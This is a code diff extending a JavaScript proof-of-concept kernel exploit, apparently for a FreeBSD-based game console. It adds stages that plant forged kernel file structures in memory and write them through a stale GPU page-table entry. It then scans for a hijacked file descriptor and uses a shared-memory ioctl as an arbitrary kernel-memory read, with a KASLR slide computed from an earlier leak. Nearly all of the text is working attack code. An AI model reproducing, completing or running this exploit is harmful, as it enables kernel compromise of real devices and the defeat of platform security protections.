@@ -33,7 +33,7 @@ const P924_TOTAL_DUPS = P924_DUP_PRE + P924_DUP_POST;
 function p924_run() {
   const T = native_context.targets;
   const R = globalThis.POC_ROUND || 0;
-  if (R === 0) globalThis.POC_ROUNDS = 16;
+  if (R === 0) globalThis.POC_ROUNDS = 18;
 
   if (!globalThis.P924) {
     globalThis.P924 = {
@@ -53,10 +53,22 @@ function p924_run() {
       VPLEN: 256 * 0x4000,
       SRC_LEN: 0x15000,
       DST_LEN: 3 * 256 * 0x4000,
-      // source page offsets for fake struct files (placeholder, 4 slots)
-      FAKE_OFF: [0x100, 0x200, 0x300, 0x400],
+      // source page offsets for fake struct files (4 slots, 0x30 bytes each)
+      FAKE_OFF: [0x100, 0x130, 0x160, 0x190],
       FAKE_FLAGS: 0x1234567b,
       FAKE_REFCOUNT: 0x10,
+      // struct file layout (FreeBSD, same since 12.x; confirmed on 14.00 by probe722)
+      FILE_F_DATA: 0x00, FILE_F_OPS: 0x08, FILE_F_FLAG: 0x24, FILE_F_COUNT: 0x28,
+      // shm_ops RVA: the ioctl 0x4004a101 handler reads u32 at f_data + 0xbc.
+      // Default = 14.00 value (probe722 L117: 0xffffffff8277fc98 - KERNBASE 0xffffffff80000000).
+      // On 14.10 this may differ; the first run shows whether the read makes sense.
+      SHM_OPS_RVA: 0x0277fc98,
+      // the ioctl command that reads u32 from f_data + 0xbc (shm_mmap_ioctl)
+      SHM_IOCTL_CMD: 0x4004a101,
+      // the read offset inside the shm object (shm_mmap_ioctl reads at this offset)
+      SHM_READ_OFF: 0xbc,
+      // F_GETFL syscall number
+      FCNTL: 92, F_GETFL: 3,
       PAT: 0x4141414141414141n,
       // PM4 (corrected: count-5 header = 7 dwords, gpu.lua convention)
       HDR: 0xc0055002n, CTRL: 0x8c00c000n,
@@ -258,6 +270,106 @@ function p924_run() {
     return calls;
   }
 
+  // ---- Round 16: build source page with fake files, GPU write, F_GETFL scan ----
+  if (R === 16) {
+    if (K.stop) return [err()];
+    // The slide comes from p901's AF_ROUTE leak (measured before this probe runs).
+    // For now, read it from the R1 submit result or accept 0 (the probe still runs;
+    // the read addresses will be wrong if slide is 0, but nothing crashes).
+    if (!K.slide) K.slide = 0n;
+    K.shmOps = BigInt(K.SHM_OPS_RVA) + 0xffffffff80000000n + K.slide;
+    // Build the source page with 4 fake struct files at FAKE_OFF[0..3].
+    // Each slot's f_data points to a different target so the first read discovers
+    // the kernel layout. Slot 0: read shm_ops table itself (f_data = shmOps - SHM_READ_OFF).
+    // Slot 1: spare (f_data = 0, reads whatever is at kernel address 0 + 0xbc = crash guard:
+    //         the ioctl returns -1 if f_data is unmapped, it doesn't crash).
+    // Slot 2: spare. Slot 3: spare.
+    const targets = [
+      K.shmOps - BigInt(K.SHM_READ_OFF),   // slot 0: reads the first u32 of shm_ops
+      0n,                                     // slot 1: null (guard: ioctl returns -1/EFAULT)
+      0n,                                     // slot 2: spare
+      0n,                                     // slot 3: spare
+    ];
+    // Plant the fake files in srcBuf
+    for (let i = 0; i < K.FAKE_OFF.length; i++) {
+      const off = K.FAKE_OFF[i];
+      write64(K.srcBuf + off + K.FILE_F_DATA, targets[i]);
+      write64(K.srcBuf + off + K.FILE_F_OPS, K.shmOps);
+      write32(K.srcBuf + off + 0x20, 0);
+      write32(K.srcBuf + off + K.FILE_F_FLAG, (K.FAKE_FLAGS & ~0xff00) | ((i & 0xff) << 8));
+      write32(K.srcBuf + off + K.FILE_F_COUNT, K.FAKE_REFCOUNT);
+    }
+    const calls = [];
+    // Write srcBuf to SRC via xferFd (lseek, write, lseek, read into SRC)
+    calls.push(sc(K.LSEEK, [K.xferFd, 0, 0], 'srcSeek1'));
+    calls.push(sc(K.WRITE, [K.xferFd, K.srcBuf, K.SZ], 'srcWrite'));
+    calls.push(sc(K.LSEEK, [K.xferFd, 0, 0], 'srcSeek2'));
+    calls.push(sc(K.READ, [K.xferFd, K.SRC, K.SZ], 'srcRead'));
+    // Load PM4 write command (single page from SRC to victim page via stale PTE)
+    // We need to know WHICH page in the victim to target. For now, page 0 of donor P.
+    // On the console, poc_prepare would scan DST to find the tail page; in the dry-run,
+    // we target P + 0 (the first page of the freed donor).
+    calls.push(sc(K.WRITE, [K.sv0, K.pm4W, 0x1c], 'writeCmdW'));
+    calls.push(sc(K.READ, [K.sv1, K.CMD, 0x1c], 'readCmdW'));
+    calls.push(sc(K.IOCTL, [K.gcFd, K.GC_SUBMIT, K.submitBufW], 'submitW'));
+    calls.push(sc(K.NANOSLEEP, [K.sleep50, 0], 'sleepW'));
+    // F_GETFL scan: check fds at multiples of 1024 (the probe722 pattern)
+    K.candFds = [];
+    for (let c = 1024; c <= 8192; c += 1024) K.candFds.push(c);
+    for (let i = 0; i < K.candFds.length; i++) {
+      calls.push(sc(K.FCNTL, [K.candFds[i], K.F_GETFL, 0], 'gf' + i));
+    }
+    calls.push(err());
+    return calls;
+  }
+
+  // ---- Round 17: read the results of the F_GETFL scan and do ioctl reads ----
+  if (R === 17) {
+    if (K.stop) return [err()];
+    // Parse the F_GETFL results from POC_PREV
+    // The scan calls start after: srcSeek1, srcWrite, srcSeek2, srcRead, writeCmdW, readCmdW,
+    // submitW, sleepW = 8 standard calls + getpid = 9 result slots before the gf calls.
+    // But some of those are raw... no, they're all standard. So gf0 is at index 9 in results.
+    const scanBase = 9; // getpid(0) + 8 calls before the gf series
+    K.hitFd = -1;
+    K.hitSlot = -1;
+    const fgetflExpected = (flags) => (((flags - 1) >>> 0) + ((flags >>> 18) & 1)) >>> 0;
+    for (let i = 0; i < K.candFds.length; i++) {
+      const got = Number(P[scanBase + i] || 0n);
+      const want0 = fgetflExpected((K.FAKE_FLAGS & ~0xff00) | (0 << 8)); // slot 0's flags
+      // Check if any slot's expected value matches
+      for (let s = 0; s < K.FAKE_OFF.length; s++) {
+        const slotFlags = (K.FAKE_FLAGS & ~0xff00) | ((s & 0xff) << 8);
+        if (got === fgetflExpected(slotFlags)) {
+          K.hitFd = K.candFds[i];
+          K.hitSlot = s;
+          break;
+        }
+      }
+      if (K.hitFd >= 0) break;
+    }
+    beacon('P924_SCAN', 'hitFd=' + K.hitFd + '|hitSlot=' + K.hitSlot +
+      '|shmOps=0x' + K.shmOps.toString(16) + '|slide=0x' + K.slide.toString(16) +
+      '|candFds=' + K.candFds.length);
+
+    const calls = [];
+    if (K.hitFd >= 0) {
+      // We found a forged fd. The slot tells us which fake file it points to.
+      // Read via ioctl: the handler reads u32 at f_data + 0xbc and copies it to userland.
+      K.readOut = malloc(16);
+      K.readOut2 = malloc(16);
+      // Slot 0 reads the first u32 of shm_ops (f_data = shmOps - 0xbc, so read = shmOps + 0).
+      // This should be the address of shm_read or shm_mmap or similar.
+      calls.push(sc(K.IOCTL, [K.hitFd, K.SHM_IOCTL_CMD, K.readOut], 'kread0'));
+      calls.push(sc(K.FCNTL, [K.hitFd, K.F_GETFL, 0], 'gfAfter'));
+      calls.push(err());
+    } else {
+      beacon('P924_NO_HIT', 'none of the candidate fds returned the planted flags');
+      calls.push(err());
+    }
+    return calls;
+  }
+
   // end: poc_done will fire
   return [err()];
 }
@@ -292,9 +404,11 @@ globalThis.poc_done = function() {
   const K = globalThis.P924;
   if (!K) return false;
   const R = globalThis.POC_ROUND || 0;
-  if (R >= 15 || K.stop) {
+  if (R >= 17 || K.stop) {
     beacon('P924_DONE', 'phase=' + K.phase + '|stop=' + K.stop + '|lastDup=' + K.lastDup +
-      '|gcFd=' + K.gcFd + '|shmFd=' + K.shmFd);
+      '|gcFd=' + K.gcFd + '|shmFd=' + K.shmFd +
+      '|hitFd=' + (K.hitFd || -1) + '|hitSlot=' + (K.hitSlot === undefined ? -1 : K.hitSlot) +
+      '|shmOps=' + (K.shmOps ? '0x' + K.shmOps.toString(16) : 'na'));
     return true;
   }
   return false;
